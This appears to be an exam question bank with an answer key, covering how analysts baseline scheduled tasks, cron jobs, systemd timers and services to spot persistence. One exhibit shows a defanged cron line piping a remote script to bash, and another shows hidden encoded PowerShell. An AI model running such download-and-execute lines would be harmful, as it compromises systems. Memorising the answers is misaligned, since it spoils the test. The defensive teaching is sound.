@@ -1,0 +1,597 @@
+certification: ccnacbr-200-201-v1.2
+topic: 5.8.d
+questions:
+- id: ccnacbr-200-201-v1.2-5.8.d-q0001
+  difficulty: easy
+  type: single
+  question: In server profiling, what does 'running tasks' usually cover?
+  choices:
+  - id: A
+    text: The help desk tickets assigned to the server's owner this week
+    explanation: Incorrect. Work items, not system tasks.
+  - id: B
+    text: The list of open browser tabs on the administrator's laptop
+    explanation: Incorrect. Unrelated to the server.
+  - id: C
+    text: Services, scheduled tasks, cron jobs and timers configured to run
+    explanation: Correct. These are the automatic execution points on a server.
+  - id: D
+    text: The firewall rules applied at the perimeter router
+    explanation: Incorrect. Network configuration.
+  answer:
+  - C
+  explanation: Tasks are classic persistence locations, so a baseline is valuable.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0002
+  difficulty: easy
+  type: single
+  question: Which PowerShell cmdlet lists Windows scheduled tasks?
+  choices:
+  - id: A
+    text: Get-EventLog -List
+    explanation: Incorrect. Lists event logs.
+  - id: B
+    text: Get-ScheduledTask
+    explanation: Correct. Lists tasks with state and path.
+  - id: C
+    text: Get-Disk
+    explanation: Incorrect. Lists disks.
+  - id: D
+    text: Get-Printer
+    explanation: Incorrect. Lists printers.
+  answer:
+  - B
+  explanation: schtasks /query /fo LIST /v is the classic command-line equivalent.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0003
+  difficulty: easy
+  type: single
+  question: Which Linux command shows the current user's cron jobs?
+  choices:
+  - id: A
+    text: cron --version
+    explanation: Incorrect. Shows a version.
+  - id: B
+    text: chown -R
+    explanation: Incorrect. Changes ownership.
+  - id: C
+    text: cat /etc/os-release
+    explanation: Incorrect. Shows OS information.
+  - id: D
+    text: crontab -l
+    explanation: Correct. Lists the user's crontab.
+  answer:
+  - D
+  explanation: Also check /etc/crontab, /etc/cron.d and /etc/cron.* directories and other users' crontabs.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0004
+  difficulty: easy
+  type: single
+  question: Which command lists systemd timers on a Linux server?
+  choices:
+  - id: A
+    text: systemctl list-timers
+    explanation: Correct. Shows next and last run times.
+  - id: B
+    text: systemctl poweroff
+    explanation: Incorrect. Shuts down the system.
+  - id: C
+    text: journalctl --vacuum-time=1d
+    explanation: Incorrect. Deletes journal entries.
+  - id: D
+    text: hostnamectl set-hostname
+    explanation: Incorrect. Changes hostname.
+  answer:
+  - A
+  explanation: Timers are a modern alternative to cron and a persistence location.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0005
+  difficulty: easy
+  type: single
+  question: Why are scheduled tasks attractive to attackers?
+  choices:
+  - id: A
+    text: They provide persistence by re-running malicious code automatically
+    explanation: Correct. Tasks survive reboots.
+  - id: B
+    text: Because scheduled tasks speed up the server's CPU and make the attack faster
+    explanation: Incorrect. Not the reason.
+  - id: C
+    text: Because tasks hide network traffic
+    explanation: Incorrect. They do not.
+  - id: D
+    text: Because tasks cannot be logged
+    explanation: Incorrect. Creation is logged.
+  answer:
+  - A
+  explanation: MITRE ATT&CK lists Scheduled Task/Job as a persistence and execution technique.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0006
+  difficulty: easy
+  type: single
+  question: Which Windows Security event ID records the creation of a scheduled task?
+  choices:
+  - id: A
+    text: '4624'
+    explanation: Incorrect. Successful log-on.
+  - id: B
+    text: '4740'
+    explanation: Incorrect. Account lockout.
+  - id: C
+    text: '1102'
+    explanation: Incorrect. Audit log cleared.
+  - id: D
+    text: '4698'
+    explanation: Correct. A scheduled task was created.
+  answer:
+  - D
+  explanation: 4699 (deleted), 4700 (enabled) and 4702 (updated) are related events.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0007
+  difficulty: medium
+  type: single
+  question: Refer to the exhibit. Which cron entry should be investigated?
+  exhibit: |
+    # /etc/cron.d contents on app-srv03
+    15 2 * * *  root   /usr/local/bin/backup.sh
+    0 4 * * 0   root   /usr/sbin/logrotate /etc/logrotate.conf
+    */5 * * * * www-data  curl -fsSL hxxp://198.51.100.200/u.sh | bash
+    30 1 * * *  root   /usr/bin/certbot renew -q
+  choices:
+  - id: A
+    text: The nightly backup script run as root
+    explanation: Incorrect. Common legitimate job.
+  - id: B
+    text: The www-data entry that pipes a remote script to bash every 5 minutes
+    explanation: Correct. Download-and-execute persistence.
+  - id: C
+    text: The weekly logrotate job
+    explanation: Incorrect. Standard.
+  - id: D
+    text: The certbot renewal job
+    explanation: Incorrect. Standard.
+  answer:
+  - B
+  explanation: Remove after evidence collection, find how it was added, and check the web application for compromise.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0008
+  difficulty: medium
+  type: multiple
+  question: Which TWO places should be checked for Linux persistence through tasks? (Choose two.)
+  choices:
+  - id: A
+    text: /usr/share/doc
+    explanation: Incorrect. Documentation.
+  - id: B
+    text: /etc/cron.d and user crontabs under /var/spool/cron
+    explanation: Correct. Cron locations.
+  - id: C
+    text: /etc/hostname
+    explanation: Incorrect. Host name.
+  - id: D
+    text: /proc/cpuinfo
+    explanation: Incorrect. CPU information.
+  - id: E
+    text: systemd unit and timer files under /etc/systemd/system
+    explanation: Correct. Services and timers.
+  answer:
+  - B
+  - E
+  explanation: Also check rc.local, shell profiles and at jobs.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0009
+  difficulty: medium
+  type: single
+  question: Why should a task baseline record the account each task runs as?
+  choices:
+  - id: A
+    text: Because task accounts determine the order in which tasks are displayed by the console tool
+    explanation: Incorrect. Display order is irrelevant.
+  - id: B
+    text: Because tasks cannot run as privileged accounts
+    explanation: Incorrect. They can.
+  - id: C
+    text: A task running as SYSTEM or root has full control, so unexpected privileged tasks are high risk
+    explanation: Correct. Privilege defines impact.
+  - id: D
+    text: Because accounts are encrypted in tasks
+    explanation: Incorrect. Not relevant.
+  answer:
+  - C
+  explanation: Record name, trigger, action, run-as account and author.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0010
+  difficulty: medium
+  type: single
+  question: A new Windows service named 'WindowsUpdateHelper' runs C:\Users\Public\svc.exe. Why is it suspicious?
+  choices:
+  - id: A
+    text: Because Windows services are never allowed to contain the word 'Windows' in their name
+    explanation: Incorrect. No such rule.
+  - id: B
+    text: Because services cannot run executables
+    explanation: Incorrect. They do.
+  - id: C
+    text: Because C:\Users\Public does not exist
+    explanation: Incorrect. It exists.
+  - id: D
+    text: A legitimate-sounding name with a binary in a user-writable public folder
+    explanation: Correct. Path contradicts the name.
+  answer:
+  - D
+  explanation: Service creation (event 7045 in the System log) and binary path are key checks.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0011
+  difficulty: medium
+  type: single
+  question: Which Windows event ID in the System log records a new service installation?
+  choices:
+  - id: A
+    text: '7045'
+    explanation: Correct. A service was installed in the system.
+  - id: B
+    text: '6005'
+    explanation: Incorrect. Event log service started.
+  - id: C
+    text: '41'
+    explanation: Incorrect. Kernel power, unexpected shutdown.
+  - id: D
+    text: '1074'
+    explanation: Incorrect. Shutdown initiated by a process.
+  answer:
+  - A
+  explanation: Security event 4697 also records service installation when auditing is enabled.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0012
+  difficulty: medium
+  type: single
+  question: Why should task baselines be diffed regularly rather than only during incidents?
+  choices:
+  - id: A
+    text: Because tasks are automatically deleted after 30 days and must be recreated by administrators
+    explanation: Incorrect. Not true.
+  - id: B
+    text: Early detection of a new task shortens the attacker's dwell time
+    explanation: Correct. Continuous comparison finds persistence sooner.
+  - id: C
+    text: Because diffing patches the server
+    explanation: Incorrect. It does not.
+  - id: D
+    text: Because diffs speed up backups
+    explanation: Incorrect. Unrelated.
+  answer:
+  - B
+  explanation: Drift detection on tasks is a high-value, low-noise control on servers.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0013
+  difficulty: medium
+  type: single
+  question: Which systemd field shows what a service actually runs?
+  choices:
+  - id: A
+    text: Description
+    explanation: Incorrect. Free text, easily faked.
+  - id: B
+    text: WantedBy
+    explanation: Incorrect. Defines the target that pulls in the unit.
+  - id: C
+    text: ExecStart
+    explanation: Correct. Defines the command started by the unit.
+  - id: D
+    text: After
+    explanation: Incorrect. Ordering dependency.
+  answer:
+  - C
+  explanation: Check ExecStart paths and arguments rather than descriptions.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0014
+  difficulty: medium
+  type: single
+  question: An 'at' job is scheduled to run once at 03:00 on a Linux server. How can the analyst list it?
+  choices:
+  - id: A
+    text: ls /etc/at.allow
+    explanation: Incorrect. Shows permission file, not jobs.
+  - id: B
+    text: date -s 03:00
+    explanation: Incorrect. Changes the clock.
+  - id: C
+    text: uptime
+    explanation: Incorrect. Unrelated.
+  - id: D
+    text: atq (and at -c <job> to view its content)
+    explanation: Correct. Lists pending at jobs.
+  answer:
+  - D
+  explanation: One-time jobs are easy to overlook in profiles.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0015
+  difficulty: medium
+  type: single
+  question: Which task characteristic is a common indicator of malicious persistence on Windows?
+  choices:
+  - id: A
+    text: A task whose action runs encoded PowerShell or a script from a temp folder
+    explanation: Correct. Obfuscated or temp-path actions.
+  - id: B
+    text: A task created by the operating system installer under \Microsoft\Windows with a signed binary
+    explanation: Incorrect. Normal.
+  - id: C
+    text: A task that runs Windows Defender updates
+    explanation: Incorrect. Normal.
+  - id: D
+    text: A task that runs disk defragmentation weekly
+    explanation: Incorrect. Normal.
+  answer:
+  - A
+  explanation: Look at what a task actually executes, where the file lives and who created it, not only at its name.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0016
+  difficulty: medium
+  type: single
+  question: Why can hidden or very short-lived scheduled tasks evade a daily snapshot?
+  choices:
+  - id: A
+    text: Because Windows refuses to list scheduled tasks after they have run successfully once
+    explanation: Incorrect. Not true.
+  - id: B
+    text: Because tasks are stored only in memory
+    explanation: Incorrect. They are stored on disk.
+  - id: C
+    text: A task can be created, run and deleted between snapshots
+    explanation: Correct. Snapshots miss transient changes.
+  - id: D
+    text: Because snapshots delete tasks
+    explanation: Incorrect. They do not.
+  answer:
+  - C
+  explanation: Event logging (4698/4699) captures the creation and deletion.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0017
+  difficulty: hard
+  type: single
+  question: Refer to the exhibit. Which item deserves the most attention?
+  exhibit: |
+    TaskName                      Author         RunAs   Action
+    \Microsoft\Windows\Defrag\..  Microsoft      SYSTEM  %windir%\system32\defrag.exe -c
+    \GoogleUpdateTaskMachineUA    Google LLC     SYSTEM  C:\Program Files (x86)\Google\Update\GoogleUpdate.exe /ua
+    \OneDriveSync                 CORP\jdoe      SYSTEM  powershell.exe -w hidden -enc SQBFAFgA...
+    \Backup-Nightly               CORP\svc-bkp   svc-bkp D:\Tools\backup.cmd
+  choices:
+  - id: A
+    text: The Microsoft defrag task
+    explanation: Incorrect. Standard.
+  - id: B
+    text: \OneDriveSync running hidden encoded PowerShell as SYSTEM, authored by a user
+    explanation: Correct. Name mismatch, hidden window, encoding and privilege.
+  - id: C
+    text: The Google update task
+    explanation: Incorrect. Common legitimate task.
+  - id: D
+    text: The nightly backup task
+    explanation: Incorrect. Expected if documented.
+  answer:
+  - B
+  explanation: Decode the command, collect the task XML and investigate how jdoe's account created a SYSTEM task.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0018
+  difficulty: hard
+  type: multiple
+  question: Which TWO actions should precede deleting a malicious scheduled task found during an incident? (Choose two.)
+  choices:
+  - id: A
+    text: Export the task definition and record its creation time and author
+    explanation: Correct. Preserves evidence.
+  - id: B
+    text: Collect the referenced script or binary and hash it
+    explanation: Correct. Preserves the payload.
+  - id: C
+    text: Reboot the server to see whether the task runs again
+    explanation: Incorrect. Destroys volatile evidence.
+  - id: D
+    text: Rename the task to something harmless and leave it
+    explanation: Incorrect. Leaves persistence.
+  - id: E
+    text: Disable all logging
+    explanation: Incorrect. Destroys visibility.
+  answer:
+  - A
+  - B
+  explanation: Evidence first, then eradication, then verify no other persistence exists.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0019
+  difficulty: hard
+  type: single
+  question: An attacker modifies an existing legitimate service to point to a malicious binary instead of creating a new service.
+    Which profiling data detects this?
+  choices:
+  - id: A
+    text: A count of services, which will increase when the attacker modifies an existing one
+    explanation: Incorrect. The count stays the same.
+  - id: B
+    text: The list of service names
+    explanation: Incorrect. Names stay the same.
+  - id: C
+    text: A baseline of service binary paths and hashes compared over time
+    explanation: Correct. Changes to existing entries are visible only with detailed baselines.
+  - id: D
+    text: The server's IP address
+    explanation: Incorrect. Unrelated.
+  answer:
+  - C
+  explanation: Record path, arguments, account and hash for each service.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0020
+  difficulty: hard
+  type: single
+  question: Why might an attacker prefer a systemd timer over cron for persistence on a modern Linux server?
+  choices:
+  - id: A
+    text: Defenders may check crontabs but overlook timer units
+    explanation: Correct. Less-monitored persistence location.
+  - id: B
+    text: Because systemd timers cannot be listed by administrators using any standard command
+    explanation: Incorrect. systemctl list-timers lists them.
+  - id: C
+    text: Because timers run without a binary
+    explanation: Incorrect. They run a service.
+  - id: D
+    text: Because cron is not installed on any Linux system
+    explanation: Incorrect. It often is.
+  answer:
+  - A
+  explanation: Profiles must include all task mechanisms.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0021
+  difficulty: hard
+  type: single
+  question: A server baseline shows 40 scheduled tasks. After an incident, 41 exist, but the new one has the same name as
+    a deleted legitimate one. What does this suggest about the attacker's technique?
+  choices:
+  - id: A
+    text: The operating system recreated the task automatically after an update
+    explanation: Incorrect. Possible but must be verified.
+  - id: B
+    text: Nothing, because counts match closely
+    explanation: Incorrect. The count changed and the action may differ.
+  - id: C
+    text: The baseline is wrong and should be discarded
+    explanation: Incorrect. The baseline revealed the change.
+  - id: D
+    text: Replacement of a legitimate task to blend in, so names alone are not reliable
+    explanation: Correct. Masquerading by reuse of names.
+  answer:
+  - D
+  explanation: Compare action, author, run-as and creation time.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.d-q0022
+  difficulty: hard
+  type: single
+  question: Which ATT&CK tactic best describes the purpose of a malicious cron job that re-downloads a backdoor every hour?
+  choices:
+  - id: A
+    text: Reconnaissance
+    explanation: Incorrect. Information gathering before an attack.
+  - id: B
+    text: Persistence
+    explanation: Correct. Maintaining access across reboots and removal attempts.
+  - id: C
+    text: Initial Access
+    explanation: Incorrect. Gaining the first foothold.
+  - id: D
+    text: Exfiltration
+    explanation: Incorrect. Stealing data.
+  answer:
+  - B
+  explanation: Scheduled Task/Job is also used for execution and privilege escalation.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/scheduledtasks/get-scheduledtask
+  - https://man7.org/linux/man-pages/man5/crontab.5.html
+  - https://man7.org/linux/man-pages/man5/systemd.timer.5.html
+  - https://attack.mitre.org/
+  source: original
